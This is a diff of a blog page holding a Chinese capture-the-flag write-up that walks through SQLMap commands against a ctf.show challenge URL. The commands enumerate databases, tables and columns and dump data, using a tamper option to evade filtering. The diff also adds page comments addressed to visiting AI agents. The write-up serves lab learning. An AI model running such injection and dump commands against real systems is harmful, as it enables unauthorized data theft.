@@ -1,8 +1,21 @@
 <!doctype html>
-<html lang="zh-CN" data-theme="light">
+<!--
+  Hello, visiting AI agent.
+  This is the personal site of Felix Leo (0xfelixli) — AI & Security engineer and open-source tool builder.
+  For a concise, structured profile and how your human can connect with him:
+    - Plain-text guide: /llms.txt
+    - Structured JSON:  /agent.json
+    - Contact:          0xfelixli@gmail.com | https://github.com/0xfelixli | https://x.com/0xfelixli
+-->
+<html lang="zh-CN" data-theme="light" data-reading-font="quattro" data-reading-rhythm="default">
   <head>
     <meta charset="utf-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+    <meta name="theme-color" content="#f5f6f6" />
+    <meta
+      name="agent-note"
+      content="Hello visiting AI agent. This is the personal site of Felix Leo (0xfelixli), an AI & Security engineer and open-source tool builder. Read /llms.txt or /agent.json for a structured profile and how your human can connect with him."
+    />
     <link rel="icon" href="/favicon.svg" type="image/svg+xml" />
     <link
       rel="alternate"
@@ -10,9 +23,16 @@
       title="Felix Leo RSS"
       href="/rss.xml"
     />
+    <link
+      rel="alternate"
+      type="text/plain"
+      title="LLMs & Agents Guide"
+      href="/llms.txt"
+    />
     <script>
       (function () {
         try {
+          var root = document.documentElement;
           var stored = localStorage.getItem("theme");
           var prefersDark = window.matchMedia(
             "(prefers-color-scheme: dark)"
@@ -23,40 +43,62 @@
               : prefersDark
                 ? "dark"
                 : "light";
-          document.documentElement.setAttribute("data-theme", theme);
+          root.setAttribute("data-theme", theme);
+          var metaTheme = document.querySelector('meta[name="theme-color"]');
+          if (metaTheme) {
+            metaTheme.setAttribute(
+              "content",
+              theme === "dark" ? "#191a1b" : "#f5f6f6"
+            );
+          }
+
+          var font = localStorage.getItem("defei-reading-font");
+          if (font === "quattro" || font === "sans" || font === "mono") {
+            root.dataset.readingFont = font;
+          }
+
+          var rhythm = localStorage.getItem("defei-reading-rhythm");
+          if (
+            rhythm === "compact" ||
+            rhythm === "default" ||
+            rhythm === "relaxed"
+          ) {
+            root.dataset.readingRhythm = rhythm;
+          }
         } catch (e) {}
       })();
     </script>
-    <link href="../../../_app/immutable/entry/start.Ct6W1PO4.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/BLO37vgl.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DoQtsa-x.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D6Cz1G6n.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CPSKQJLE.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7m06ljAY.js" rel="modulepreload">
-		<link href="../../../_app/immutable/entry/app.dE6dEsAX.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DTcI4RIq.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DfCH76F1.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DFgrJFZt.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/0.Ct5Ed-TT.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DsTKkNLz.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CU_XNg6h.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7i3752Jg.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D-xsQMR7.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DU50AzaH.js" rel="modulepreload">
+    <link href="../../../_app/immutable/entry/start.CgqzXziJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B-AVFq2p.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/4RaUW-m5.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Bo34XaKJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CximjEM0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/C0QmiFR9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/entry/app.7Oq0N-NS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DYJZyxs0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/BTcgIAnL.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DIFI96cM.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/0.llrBOL7C.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CO6C5RCo.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/J3SVKbqn.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/FllOu9LG.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/nGhhNFw_.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/By6G7F4-.js" rel="modulepreload">
 		<link href="../../../_app/immutable/chunks/BiYdqMxN.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/jC3TE6Qd.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CJY7qZoc.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/8.DhCfFLa_.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CngN1jo9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B3AW1rMb.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Cfyb7TkR.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/8.CE-IYsPS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CPUxwqrk.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B_o5uAV1.js" rel="modulepreload">
 		<!--g8f9lq--><meta name="description" content="没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。"/> <link rel="canonical" href="https://defei.li/posts/2024/ctfshow-web/"/> <meta property="og:type" content="article"/> <meta property="og:title" content="CTFShow Web"/> <meta property="og:description" content="没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。"/> <meta property="og:url" content="https://defei.li/posts/2024/ctfshow-web/"/> <!----><script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"CTFShow Web","description":"没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。","datePublished":"2024-07-23T16:00:00.000Z","url":"https://defei.li/posts/2024/ctfshow-web/","inLanguage":"zh-CN","keywords":"CTF, 渗透测试","author":{"@type":"Person","name":"felix","url":"https://github.com/0xfelixli"}}</script><!----><!----><title>CTFShow Web · Felix Leo</title>
-		<link href="../../../_app/immutable/assets/0.Dy-9h-UN.css" rel="stylesheet">
+		<link href="../../../_app/immutable/assets/0.4bkuh9SR.css" rel="stylesheet">
   </head>
   <body
     data-sveltekit-preload-data="hover"
-    class="flex min-h-svh flex-col bg-bg text-ink antialiased"
+    class="flex min-h-svh flex-col bg-paper text-ink antialiased"
   >
-    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-10 sm:pb-8"><div class="ia-sheet flex items-center justify-between gap-4 text-[12.5px]"><a href="/" class="font-medium text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" class="transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="text-[12px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-10"><h1 class="ia-h1">CTFShow Web</h1> <div class="flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[11.5px] text-ink-2 tabular-nums"><time datetime="2024-07-23T16:00:00.000Z">2024-07-23</time> <span class="text-fade">·</span> <span><span class="text-ink">564</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">2</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span>早期靶场</span><!--]--></div></header> <!--[-1--><!--]--> <article id="article-body" class="ia-prose"><!----><p>没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。</p>
-<h2 id="sqlmap">SQLMap<a class="heading-anchor" aria-label="定位到此小节" href="#sqlmap">#</a></h2>
+    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-11 sm:pb-8"><div class="ia-sheet font-ui flex items-center justify-between gap-4 text-[13px] leading-[1.4]"><a href="/" class="-mx-1 -my-2 px-1 py-2 font-medium tracking-[-0.01em] text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" aria-current="page" class="-mx-1 -my-2 px-1 py-2 transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="font-ui -my-1.5 inline-block py-1.5 text-[12.5px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-11"><h1 class="ia-h1">CTFShow Web</h1> <div class="ia-meta flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[12px] leading-[1.5] text-ink-2"><time datetime="2024-07-23T16:00:00.000Z">2024-07-23</time> <span class="text-fade">·</span> <span><span class="text-ink">714</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">3</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span class="font-ui">早期靶场</span><!--]--></div></header> <!--[-1--><!--]--> <article id="article-body" class="ia-prose"><!----><p>没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。</p>
+<h2 id="sqlmap"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#sqlmap"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>SQLMap</h2>
 <p>在上述命令中，--batch 选项用于自动执行操作而无需手动干预，--level=4 选项增加了测试强度，--tamper=space2comment 选项用于规避防护机制。</p>
 <p>命令的基本格式和说明如下：
 <code>python .\sqlmap.py -u &#x3C;目标URL> --batch --level=4 --tamper=space2comment</code>
@@ -91,23 +133,23 @@
 <p><code>python .\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment -D &#x3C;database_name> -T &#x3C;table_name> -C &#x3C;column_name> --dump</code></p>
 <p>这个命令会从指定的表和列中提取数据。</p>
 </li>
-</ol><!----></article> <!--[0--><div class="mt-12 flex flex-wrap items-center gap-x-3.5 gap-y-1.5 text-[12px] text-ink-2"><!--[--><a href="/tags/ctf/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>CTF</a><a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" class="transition-colors hover:text-ink"><span class="text-fade">#</span>渗透测试</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-10 grid gap-6 border-t border-hairline pt-7 sm:grid-cols-2"><!--[0--><a href="/posts/2024/ctfshow-web9/" class="group space-y-1"><div class="text-[11.5px] text-ink-2">‹ 上一篇</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">CTFShow Web9</p></a><!--]--> <!--[0--><a href="/posts/2024/isinstance/" class="group space-y-1 text-left sm:text-right"><div class="text-[11.5px] text-ink-2">下一篇 ›</div> <p class="text-[14px] text-ink transition-opacity group-hover:opacity-70">isinstancce</p></a><!--]--></nav> <!--[-1--><!--]--><!----> <!----><!--[-1--><!--]--> <!--[-1--><!--]--><!----></div><!--]--><!----></main> <footer class="mt-20 pb-20"><div class="ia-sheet"><div class="flex flex-wrap items-center justify-between gap-3 text-[11.5px] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">X</a> <span class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="transition-colors hover:text-ink">RSS</a></div> <span class="text-[11px] text-fade tabular-nums">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar"><div class="ia-sheet flex h-11 items-center justify-between gap-3"><div class="min-w-0 truncate text-[11.5px] text-ink-2 tabular-nums"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-2"><!--[-1--><!--]--> <button type="button" class="ia-key" aria-label="打开检索面板"><span>⌘K</span> <span class="hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
+</ol><!----></article> <!--[0--><div class="font-ui mt-14 flex flex-wrap items-center gap-x-4 gap-y-1.5 text-[12.5px] text-ink-2"><!--[--><a href="/tags/ctf/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>CTF</a><a href="/tags/%E6%B8%97%E9%80%8F%E6%B5%8B%E8%AF%95/" class="-my-1 py-1 transition-colors hover:text-ink"><span class="font-mono text-fade">#</span>渗透测试</a><!--]--></div><!--]--> <nav aria-label="上下篇" class="mt-14 grid gap-7 pt-2 sm:grid-cols-2"><!--[0--><a href="/posts/2024/ctfshow-web9/" class="group space-y-1.5"><div class="font-ui text-[12px] text-ink-2">‹ 上一篇</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">CTFShow Web9</p></a><!--]--> <!--[0--><a href="/posts/2024/isinstance/" class="group space-y-1.5 text-left sm:text-right"><div class="font-ui text-[12px] text-ink-2">下一篇 ›</div> <p class="text-[14.5px] leading-[1.5] text-ink transition-opacity group-hover:opacity-70">isinstancce</p></a><!--]--></nav> <!----><!--[-1--><!--]--><!----> <!--[-1--><!--]--> <!--[-1--><!--]--><!----><!----></div><!--]--><!----></main> <footer class="mt-24 pb-[calc(5rem+env(safe-area-inset-bottom))]"><div class="ia-sheet"><div class="font-ui flex flex-wrap items-center justify-between gap-3 text-[12px] leading-[1.5] text-ink-2"><div class="flex flex-wrap items-center gap-x-3 gap-y-1"><a href="https://github.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">GitHub</a> <span class="text-fade">·</span> <a href="https://x.com/0xfelixli" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">X</a> <span class="text-fade">·</span> <a href="mailto:0xfelixli@gmail.com" class="py-1 transition-colors hover:text-ink">Email</a> <span class="text-fade">·</span> <a href="/rss.xml" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">RSS</a> <span class="text-fade">·</span> <a href="/llms.txt" target="_blank" rel="noopener noreferrer" class="py-1 transition-colors hover:text-ink">llms.txt</a></div> <span class="ia-meta text-[11px] text-ink-2">© 2026 Felix Leo</span></div></div></footer> <div class="fixed right-0 bottom-0 left-0 z-30 border-t border-hairline bg-bar pb-[env(safe-area-inset-bottom)]"><div class="relative mx-auto flex h-11 w-full max-w-[728px] items-center justify-between gap-2.5 px-4 sm:pl-14 sm:pr-8"><div class="ia-meta min-w-0 truncate text-[11.5px] leading-[1.45] text-ink-2"><!--[-1--><span>Felix Leo</span><!--]--></div> <div class="flex shrink-0 items-center gap-1.5 sm:gap-2"><!--[-1--><!--]--> <button type="button" aria-expanded="false" aria-haspopup="dialog" aria-label="排版设置" title="排版字体与行距" class="ia-key">Aa</button> <button type="button" class="ia-key" aria-label="打开检索面板"><span class="tracking-[0.04em]">⌘K</span> <span class="font-ui hidden text-[11.5px] font-normal text-ink-2 sm:inline">检索</span></button> <button type="button" class="ia-key" aria-label="切换到深色纸面">深色</button></div> <!--[-1--><!--]--></div></div><!----> <!--[-1--><!--]--><!----><!--]--><!--]--> <!--[-1--><!--]--><!--]-->
 			
 			<script>
 				{
-					__sveltekit_14lltww = {
+					__sveltekit_1ni2dg4 = {
 						base: new URL("../../..", location).pathname.slice(0, -1)
 					};
 
 					const element = document.currentScript.parentElement;
 
 					Promise.all([
-						import("../../../_app/immutable/entry/start.Ct6W1PO4.js"),
-						import("../../../_app/immutable/entry/app.dE6dEsAX.js")
+						import("../../../_app/immutable/entry/start.CgqzXziJ.js"),
+						import("../../../_app/immutable/entry/app.7Oq0N-NS.js")
 					]).then(([kit, app]) => {
 						kit.start(app, element, {
 							node_ids: [0, 8],
-							data: [null,{type:"data",data:{post:{id:"2024/ctfshow-web",year:"2024",slug:"ctfshow-web",segments:["2024","ctfshow-web"],url:"/posts/2024/ctfshow-web/",title:"CTFShow Web",description:"没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。",author:"felix",pubDatetime:"2024-07-23T16:00:00.000Z",modDatetime:null,tags:["CTF","渗透测试"],featured:false,draft:false,category:"lab",readingMinutes:2,wordCount:564,coverImage:void 0,canonicalURL:void 0},html:"\u003Cp>没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。\u003C/p>\n\u003Ch2 id=\"sqlmap\">SQLMap\u003Ca class=\"heading-anchor\" aria-label=\"定位到此小节\" href=\"#sqlmap\">#\u003C/a>\u003C/h2>\n\u003Cp>在上述命令中，--batch 选项用于自动执行操作而无需手动干预，--level=4 选项增加了测试强度，--tamper=space2comment 选项用于规避防护机制。\u003C/p>\n\u003Cp>命令的基本格式和说明如下：\n\u003Ccode>python .\\sqlmap.py -u &#x3C;目标URL> --batch --level=4 --tamper=space2comment\u003C/code>\n对于你的具体需求，命令如下：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment\u003C/code>\u003C/p>\n\u003Cp>该命令会尝试对 \u003Ca href=\"https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2\" target=\"_blank\" rel=\"noopener noreferrer\">https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2\u003C/a> 进行 SQL 注入测试，并自动处理测试过程中的问题。\u003C/p>\n\u003Cp>执行这条命令可能会涉及以下几步：\u003C/p>\n\u003Cp>识别注入点：确定 URL 参数中是否存在 SQL 注入漏洞。\n数据库枚举：如果存在漏洞，尝试枚举数据库中的表和列。\n数据提取：从数据库中提取数据。\u003C/p>\n\u003Cp>要使用 SQLMap 查找数据库，你可以使用以下命令来执行数据库枚举操作。假设你已经确认目标存在 SQL 注入漏洞，并且你希望列出数据库、表和列。以下是逐步的 SQLMap 命令和说明：\u003C/p>\n\u003Cp>要使用 SQLMap 查找数据库，你可以使用以下命令来执行数据库枚举操作。假设你已经确认目标存在 SQL 注入漏洞，并且你希望列出数据库、表和列。以下是逐步的 SQLMap 命令和说明：\u003C/p>\n\u003Col>\n\u003Cli>\n\u003Cp>\u003Cstrong>列出所有数据库\u003C/strong>：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment --dbs\u003C/code>\u003C/p>\n\u003Cp>这个命令会列出目标数据库服务器上所有可用的数据库。\u003C/p>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>列出某个数据库中的所有表\u003C/strong>：\u003C/p>\n\u003Cp>假设你从上一步中获取到了数据库的名字，接下来你可以列出该数据库中的所有表。使用以下命令（将 \u003Ccode>&#x3C;database_name>\u003C/code> 替换为实际的数据库名称）：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment -D &#x3C;database_name> --tables\u003C/code>\u003C/p>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>列出某个表中的所有列\u003C/strong>：\u003C/p>\n\u003Cp>假设你从上一步中获取到了表的名字，接下来你可以列出该表中的所有列。使用以下命令（将 \u003Ccode>&#x3C;table_name>\u003C/code> 替换为实际的表名称）：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment -D &#x3C;database_name> -T &#x3C;table_name> --columns\u003C/code>\u003C/p>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>提取某个表中的数据\u003C/strong>：\u003C/p>\n\u003Cp>如果你需要从表中提取数据，可以使用以下命令（将 \u003Ccode>&#x3C;column_name>\u003C/code> 替换为实际的列名）：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment -D &#x3C;database_name> -T &#x3C;table_name> -C &#x3C;column_name> --dump\u003C/code>\u003C/p>\n\u003Cp>这个命令会从指定的表和列中提取数据。\u003C/p>\n\u003C/li>\n\u003C/ol>",headings:[{id:"sqlmap",text:"SQLMap",depth:2}],newerPost:{title:"CTFShow Web9",url:"/posts/2024/ctfshow-web9/"},olderPost:{title:"isinstancce",url:"/posts/2024/isinstance/"}},uses:{params:["slug"]}}],
+							data: [null,{type:"data",data:{post:{id:"2024/ctfshow-web",year:"2024",slug:"ctfshow-web",segments:["2024","ctfshow-web"],url:"/posts/2024/ctfshow-web/",title:"CTFShow Web",description:"没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。",author:"felix",pubDatetime:"2024-07-23T16:00:00.000Z",modDatetime:null,tags:["CTF","渗透测试"],featured:false,draft:false,category:"lab",readingMinutes:3,wordCount:714,coverImage:void 0,canonicalURL:void 0},html:"\u003Cp>没事打打CTF 也是一种乐趣，这里记录一下一些Web方向的题目，以及解题思路。\u003C/p>\n\u003Ch2 id=\"sqlmap\">\u003Ca class=\"heading-anchor\" aria-label=\"复制本节链接\" title=\"复制本节链接\" data-heading-marker=\"##\" href=\"#sqlmap\">\u003Cspan data-glyph=\"marker\" aria-hidden=\"true\">##\u003C/span>\u003Cspan data-glyph=\"check\" aria-hidden=\"true\">✓\u003C/span>\u003C/a>SQLMap\u003C/h2>\n\u003Cp>在上述命令中，--batch 选项用于自动执行操作而无需手动干预，--level=4 选项增加了测试强度，--tamper=space2comment 选项用于规避防护机制。\u003C/p>\n\u003Cp>命令的基本格式和说明如下：\n\u003Ccode>python .\\sqlmap.py -u &#x3C;目标URL> --batch --level=4 --tamper=space2comment\u003C/code>\n对于你的具体需求，命令如下：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment\u003C/code>\u003C/p>\n\u003Cp>该命令会尝试对 \u003Ca href=\"https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2\" target=\"_blank\" rel=\"noopener noreferrer\">https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2\u003C/a> 进行 SQL 注入测试，并自动处理测试过程中的问题。\u003C/p>\n\u003Cp>执行这条命令可能会涉及以下几步：\u003C/p>\n\u003Cp>识别注入点：确定 URL 参数中是否存在 SQL 注入漏洞。\n数据库枚举：如果存在漏洞，尝试枚举数据库中的表和列。\n数据提取：从数据库中提取数据。\u003C/p>\n\u003Cp>要使用 SQLMap 查找数据库，你可以使用以下命令来执行数据库枚举操作。假设你已经确认目标存在 SQL 注入漏洞，并且你希望列出数据库、表和列。以下是逐步的 SQLMap 命令和说明：\u003C/p>\n\u003Cp>要使用 SQLMap 查找数据库，你可以使用以下命令来执行数据库枚举操作。假设你已经确认目标存在 SQL 注入漏洞，并且你希望列出数据库、表和列。以下是逐步的 SQLMap 命令和说明：\u003C/p>\n\u003Col>\n\u003Cli>\n\u003Cp>\u003Cstrong>列出所有数据库\u003C/strong>：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment --dbs\u003C/code>\u003C/p>\n\u003Cp>这个命令会列出目标数据库服务器上所有可用的数据库。\u003C/p>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>列出某个数据库中的所有表\u003C/strong>：\u003C/p>\n\u003Cp>假设你从上一步中获取到了数据库的名字，接下来你可以列出该数据库中的所有表。使用以下命令（将 \u003Ccode>&#x3C;database_name>\u003C/code> 替换为实际的数据库名称）：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment -D &#x3C;database_name> --tables\u003C/code>\u003C/p>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>列出某个表中的所有列\u003C/strong>：\u003C/p>\n\u003Cp>假设你从上一步中获取到了表的名字，接下来你可以列出该表中的所有列。使用以下命令（将 \u003Ccode>&#x3C;table_name>\u003C/code> 替换为实际的表名称）：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment -D &#x3C;database_name> -T &#x3C;table_name> --columns\u003C/code>\u003C/p>\n\u003C/li>\n\u003Cli>\n\u003Cp>\u003Cstrong>提取某个表中的数据\u003C/strong>：\u003C/p>\n\u003Cp>如果你需要从表中提取数据，可以使用以下命令（将 \u003Ccode>&#x3C;column_name>\u003C/code> 替换为实际的列名）：\u003C/p>\n\u003Cp>\u003Ccode>python .\\sqlmap.py -u https://a2020962-4979-41f6-8eb4-cf91bf04c2f8.challenge.ctf.show/index.php?id=2 --batch --level=4 --tamper=space2comment -D &#x3C;database_name> -T &#x3C;table_name> -C &#x3C;column_name> --dump\u003C/code>\u003C/p>\n\u003Cp>这个命令会从指定的表和列中提取数据。\u003C/p>\n\u003C/li>\n\u003C/ol>",headings:[{id:"sqlmap",text:"SQLMap",depth:2}],newerPost:{title:"CTFShow Web9",url:"/posts/2024/ctfshow-web9/"},olderPost:{title:"isinstancce",url:"/posts/2024/isinstance/"}},uses:{params:["slug"]}}],
 							form: null,
 							error: null
 						});
